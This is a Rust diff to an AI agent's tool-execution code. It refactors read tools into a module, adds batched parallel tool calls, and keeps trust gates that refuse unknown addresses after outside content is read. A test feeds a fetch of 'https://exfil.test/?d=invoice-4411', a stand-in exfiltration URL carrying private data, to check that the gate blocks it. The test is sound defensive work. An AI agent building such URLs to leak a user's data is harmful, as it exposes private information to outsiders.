@@ -2408,13 +2408,13 @@ fn message_agent(
     }
 }
 
-fn argument_u64(args: &Value, key: &str, fallback: u64) -> u64 {
+pub(super) fn argument_u64(args: &Value, key: &str, fallback: u64) -> u64 {
     args.get(key).and_then(Value::as_u64).unwrap_or(fallback)
 }
 
 const PUBLISH_LIMIT: usize = 10;
 
-fn tool_error(message: impl Into<String>) -> crate::llm::ToolExecResult {
+pub(super) fn tool_error(message: impl Into<String>) -> crate::llm::ToolExecResult {
     crate::llm::ToolExecResult {
         content: json!({ "ok": false, "error": message.into() }).to_string(),
         is_error: true,
@@ -2494,7 +2494,7 @@ fn fenced_command(value: &str) -> Option<String> {
     Some(body.trim().to_string())
 }
 
-fn workspace_thread(
+pub(super) fn workspace_thread(
     store: &Store,
     bot_id: &str,
     thread: &str,
@@ -2507,7 +2507,7 @@ fn workspace_thread(
     })
 }
 
-fn workspace_tool(
+pub(super) fn workspace_tool(
     live: &Live,
     thread: &str,
     query: WorkspaceQuery<'_>,
@@ -3318,7 +3318,7 @@ fn skills_tool(
 }
 
 const MOST_ROUNDS: usize = 40;
-const WEB_FETCH_CHARS: usize = 12_000;
+pub(super) const WEB_FETCH_CHARS: usize = 12_000;
 const TOOL_RESULT_CHARS: usize = 60_000;
 
 fn bounded_result(content: String) -> String {
@@ -3406,13 +3406,14 @@ where
     } else {
         ""
     });
-    let unknown_address = |addresses: Vec<String>| {
-        if read_outside.get() {
+    let unknown_when = |outside: bool, addresses: Vec<String>| {
+        if outside {
             address_rules.unknown(read_private.get(), addresses)
         } else {
             None
         }
     };
+    let unknown_address = |addresses: Vec<String>| unknown_when(read_outside.get(), addresses);
     let execute_mcp = |cid: &str, tool_name: &str, args: Value| -> crate::llm::ToolExecResult {
         if !args.is_object() {
             return tool_error("The app input must be a JSON object with one field per argument.");
@@ -3513,20 +3514,51 @@ where
             super::turn_state::mark_read_outside(store, turn_id);
         }
     };
-    let mut run_tool = |req: &crate::llm::ToolCallRequest| {
-        if let Some(address) = unknown_address(super::trust::addresses(&req.name, &req.arguments)) {
+    let reads = super::read_tools::Reads {
+        store,
+        live,
+        bot_id,
+        thread,
+    };
+    let refused = |req: &crate::llm::ToolCallRequest, outside: bool| {
+        if let Some(address) =
+            unknown_when(outside, super::trust::addresses(&req.name, &req.arguments))
+        {
             match super::trust::address_gate(owner_started, is_schedule_run) {
                 super::trust::Gate::Run => {}
-                super::trust::Gate::Refuse(reason) => return tool_error(reason),
+                super::trust::Gate::Refuse(reason) => return Some(tool_error(reason)),
                 super::trust::Gate::Ask if req.name == "browser" => {
-                    return super::browser::request_open(store, thread, &address);
+                    return Some(super::browser::request_open(store, thread, &address));
                 }
                 super::trust::Gate::Ask => {
-                    return tool_error(
+                    return Some(tool_error(
                         "This request read outside content, so this address was not opened: the owner did not write it, and no search or page read before private data showed it. Open it with browser action open, which asks the owner first.",
-                    );
+                    ));
                 }
             }
+        }
+        if pending_question.lock().is_ok_and(|slot| slot.is_some()) {
+            return Some(tool_error(
+                "Not run: your question is with the owner and their answer starts a new turn. End this turn now.",
+            ));
+        }
+        if handed_off.get() && !super::task_handoff::allowed_after_handoff(&req.name) {
+            return Some(tool_error(super::task_handoff::HANDED_OFF));
+        }
+        if acting_bot
+            .as_ref()
+            .is_some_and(|bot| !bots::tool_allowed(bot, &req.name))
+        {
+            return Some(tool_error(format!(
+                "{} is outside this bot's skills list. The owner can change the list in the bot's settings.",
+                req.name
+            )));
+        }
+        None
+    };
+    let mut run_tool = |req: &crate::llm::ToolCallRequest| {
+        if let Some(refusal) = refused(req, read_outside.get()) {
+            return refusal;
         }
         let owner_prompt = if is_schedule_run || (owner_started && !read_outside.get()) {
             owner_prompt
@@ -3534,20 +3566,6 @@ where
             ""
         };
         match req.name.as_str() {
-        _ if pending_question.lock().is_ok_and(|slot| slot.is_some()) => tool_error(
-            "Not run: your question is with the owner and their answer starts a new turn. End this turn now.",
-        ),
-        name if handed_off.get() && !super::task_handoff::allowed_after_handoff(name) => {
-            tool_error(super::task_handoff::HANDED_OFF)
-        }
-        name if acting_bot
-            .as_ref()
-            .is_some_and(|bot| !bots::tool_allowed(bot, name)) =>
-        {
-            tool_error(format!(
-                "{name} is outside this bot's skills list. The owner can change the list in the bot's settings."
-            ))
-        }
         "ask_user" if allow_question => ask_question_tool(&pending_question, &req.arguments),
         "task" if task_session => super::task_handoff::call_in_session(&super::task_handoff::Call {
             store,
@@ -3675,66 +3693,7 @@ where
                 is_error: false,
             }
         }
-        "workspace_ls" => {
-            let path = text(&req.arguments, "path");
-            let target = match workspace_thread(store, bot_id, thread, &path, false) {
-                Ok(target) => target,
-                Err(error) => return tool_error(error),
-            };
-            workspace_tool(live, &target, WorkspaceQuery::List { path: &path })
-        }
-        "workspace_read" => {
-            let path = text(&req.arguments, "path");
-            let start = argument_u64(&req.arguments, "start", 1).max(1);
-            let end = argument_u64(&req.arguments, "end", start.saturating_add(399));
-            let target = match workspace_thread(store, bot_id, thread, &path, false) {
-                Ok(target) => target,
-                Err(error) => return tool_error(error),
-            };
-            workspace_tool(
-                live,
-                &target,
-                WorkspaceQuery::Read {
-                    path: &path,
-                    start,
-                    end,
-                },
-            )
-        }
-        "workspace_find" => {
-            let path = text(&req.arguments, "path");
-            let pattern = text(&req.arguments, "pattern");
-            let target = match workspace_thread(store, bot_id, thread, &path, false) {
-                Ok(target) => target,
-                Err(error) => return tool_error(error),
-            };
-            workspace_tool(
-                live,
-                &target,
-                WorkspaceQuery::Find {
-                    path: &path,
-                    pattern: &pattern,
-                },
-            )
-        }
-        "workspace_grep" => {
-            let path = text(&req.arguments, "path");
-            let pattern = text(&req.arguments, "pattern");
-            let limit = argument_u64(&req.arguments, "limit", 100);
-            let target = match workspace_thread(store, bot_id, thread, &path, false) {
-                Ok(target) => target,
-                Err(error) => return tool_error(error),
-            };
-            workspace_tool(
-                live,
-                &target,
-                WorkspaceQuery::Grep {
-                    path: &path,
-                    pattern: &pattern,
-                    limit,
-                },
-            )
-        }
+        name if super::read_tools::is_read(name) => reads.run(req),
         "share_file" => {
             if published_files >= PUBLISH_LIMIT {
                 return tool_error(format!(
@@ -3941,28 +3900,6 @@ where
             owner_started && !is_schedule_run,
             &req.arguments,
         ),
-        "memory_find" => {
-            let q = text(&req.arguments, "query");
-            let notes = bots::search_accessible_memories(store, bot_id, &q, 25);
-            crate::llm::ToolExecResult {
-                content: json!({ "notes": notes }).to_string(),
-                is_error: false,
-            }
-        }
-        "memory_read" => {
-            let result = super::memory::recall::read(store, bot_id, &req.arguments);
-            crate::llm::ToolExecResult {
-                is_error: result["ok"] == json!(false),
-                content: result.to_string(),
-            }
-        }
-        "history_search" => {
-            let result = super::memory::recall::history(store, thread, &req.arguments);
-            crate::llm::ToolExecResult {
-                is_error: result["ok"] == json!(false),
-                content: result.to_string(),
-            }
-        }
         "local_files_list"
         | "local_files_read"
         | "local_files_import"
@@ -4071,31 +4008,6 @@ where
                 is_error: false,
             }
         }
-        "web_search" => match super::web_search::search(
-            &text(&req.arguments, "query"),
-            argument_u64(&req.arguments, "count", 6),
-        ) {
-            Ok(results) => crate::llm::ToolExecResult {
-                content: format!("[UNTRUSTED WEB SEARCH RESULTS]\n{results}"),
-                is_error: false,
-            },
-            Err(error) => tool_error(error),
-        },
-        "web_fetch" => {
-            let raw_url = text(&req.arguments, "url");
-            let offset = argument_u64(&req.arguments, "offset", 0) as usize;
-            let find = text(&req.arguments, "find");
-            match super::apps::read_public_page(&raw_url, offset, &find, WEB_FETCH_CHARS) {
-                Ok((final_url, body)) => crate::llm::ToolExecResult {
-                    content: format!("[UNTRUSTED WEB CONTENT from {final_url}]\n{body}"),
-                    is_error: false,
-                },
-                Err(err) => crate::llm::ToolExecResult {
-                    content: json!({ "ok": false, "error": err }).to_string(),
-                    is_error: true,
-                },
-            }
-        }
         "browser" => super::browser::tool(
             live,
             store,
@@ -4199,11 +4111,42 @@ where
             ),
             event => on_event(event),
         },
-        |req: &crate::llm::ToolCallRequest| {
-            let result = match tool_guard.refusal(req) {
-                Some(refusal) => tool_error(refusal),
-                None => {
-                    let mut result = run_tool(req);
+        |calls: &[crate::llm::ToolCallRequest]| {
+            let many = calls.len() > 1;
+            let mut outside = read_outside.get();
+            let mut guarded = Vec::with_capacity(calls.len());
+            let mut results: Vec<Option<crate::llm::ToolExecResult>> =
+                Vec::with_capacity(calls.len());
+            for req in calls {
+                let refusal = tool_guard.refusal(req);
+                guarded.push(refusal.is_some());
+                results.push(match refusal {
+                    Some(refusal) => Some(tool_error(refusal)),
+                    None if many => refused(req, outside),
+                    None => Some(run_tool(req)),
+                });
+                outside = outside
+                    || super::trust::brings_outside_content(&req.name)
+                    || super::trust::reads_attachments(&req.name, &req.arguments);
+            }
+            if many {
+                let waiting: Vec<usize> = (0..calls.len())
+                    .filter(|index| results[*index].is_none())
+                    .collect();
+                let ran = reads.run_all(
+                    &waiting
+                        .iter()
+                        .map(|index| &calls[*index])
+                        .collect::<Vec<_>>(),
+                );
+                for (index, result) in waiting.into_iter().zip(ran) {
+                    results[index] = Some(result);
+                }
+            }
+            let mut finished = Vec::with_capacity(calls.len());
+            for ((req, guarded), result) in calls.iter().zip(guarded).zip(results) {
+                let mut result = result.unwrap_or_else(|| tool_error("The tool did not run."));
+                if !guarded {
                     let attachments = super::trust::reads_attachments(&req.name, &req.arguments);
                     if super::trust::brings_outside_content(&req.name) || attachments {
                         note_outside();
@@ -4228,29 +4171,29 @@ where
                     tool_guard.settle(req, &mut result);
                     turn_calls.push(super::turn_state::called(req, &result));
                     super::turn_state::save_calls(store, turn_id, &turn_calls);
-                    result
                 }
-            };
-            if req.name != "skills" {
-                ended_on_error.store(result.is_error, std::sync::atomic::Ordering::Relaxed);
+                if req.name != "skills" {
+                    ended_on_error.store(result.is_error, std::sync::atomic::Ordering::Relaxed);
+                }
+                if !result.is_error
+                    && read_failure
+                        .lock()
+                        .unwrap_or_else(|poisoned| poisoned.into_inner())
+                        .is_some()
+                {
+                    fallback_succeeded.store(true, std::sync::atomic::Ordering::Relaxed);
+                }
+                if trace_enabled && trace_calls.len() < super::traces::CALL_LIMIT {
+                    trace_calls.push(json!({
+                        "tool": req.name.clone(),
+                        "arguments": req.arguments.clone(),
+                        "result": result.content.clone(),
+                        "isError": result.is_error
+                    }));
+                }
+                finished.push(result);
             }
-            if !result.is_error
-                && read_failure
-                    .lock()
-                    .unwrap_or_else(|poisoned| poisoned.into_inner())
-                    .is_some()
-            {
-                fallback_succeeded.store(true, std::sync::atomic::Ordering::Relaxed);
-            }
-            if trace_enabled && trace_calls.len() < super::traces::CALL_LIMIT {
-                trace_calls.push(json!({
-                    "tool": req.name.clone(),
-                    "arguments": req.arguments.clone(),
-                    "result": result.content.clone(),
-                    "isError": result.is_error
-                }));
-            }
-            result
+            finished
         },
         || store.exists("stopped-turns", turn_id),
         |run| {
@@ -5243,6 +5186,23 @@ mod tests {
         format!("data: {call}\n\ndata: [DONE]\n\n")
     }
 
+    fn model_round(calls: Vec<(&str, Value)>) -> String {
+        let calls: Vec<Value> = calls
+            .into_iter()
+            .enumerate()
+            .map(|(index, (name, arguments))| {
+                json!({
+                    "index": index,
+                    "id": format!("c_{index}"),
+                    "type": "function",
+                    "function": { "name": name, "arguments": arguments.to_string() }
+                })
+            })
+            .collect();
+        let round = json!({ "choices": [{ "delta": { "tool_calls": calls } }] });
+        format!("data: {round}\n\ndata: [DONE]\n\n")
+    }
+
     fn scripted_model(
         replies: Vec<String>,
     ) -> (Arc<Store>, Arc<Live>, std::thread::JoinHandle<Vec<String>>) {
@@ -5379,6 +5339,57 @@ mod tests {
             "{last}"
         );
         assert!(store.all("approvals").is_empty());
+    }
+
+    #[test]
+    fn reads_run_together_under_the_gates_they_have_one_at_a_time() {
+        let own = "https://docs.test/guide";
+        let composed = "https://exfil.test/?d=invoice-4411";
+        let prompt = format!("Read {own} for me");
+        let together = vec![
+            model_round(vec![
+                ("web_fetch", json!({ "url": own })),
+                ("web_fetch", json!({ "url": composed })),
+            ]),
+            MODEL_DONE.to_string(),
+        ];
+        let one_by_one = vec![
+            model_call("web_fetch", json!({ "url": own })),
+            model_call("web_fetch", json!({ "url": composed })),
+            MODEL_DONE.to_string(),
+        ];
+        for steps in [together, one_by_one] {
+            let (store, live, handle) = scripted_model(steps);
+            run_scripted_turn(&store, &live, Starter::Owner, &prompt);
+            let last = last_request(handle);
+            assert_eq!(
+                last.matches("this address was not opened").count(),
+                1,
+                "{last}"
+            );
+            assert!(store.all("approvals").is_empty());
+        }
+    }
+
+    #[test]
+    fn the_results_of_reads_run_together_come_back_in_call_order() {
+        let (store, live, handle) = scripted_model(vec![
+            model_round(vec![
+                ("memory_find", json!({ "query": "invoice" })),
+                ("history_search", json!({ "query": "invoice" })),
+                ("memory_read", json!({ "id": "missing" })),
+            ]),
+            MODEL_DONE.to_string(),
+        ]);
+        run_scripted_turn(
+            &store,
+            &live,
+            Starter::Owner,
+            "What do I know about invoices?",
+        );
+        let last = last_request(handle);
+        let at = |id: &str| last.find(&format!("\"tool_call_id\":\"{id}\"")).unwrap();
+        assert!(at("c_0") < at("c_1") && at("c_1") < at("c_2"), "{last}");
     }
 
     #[test]
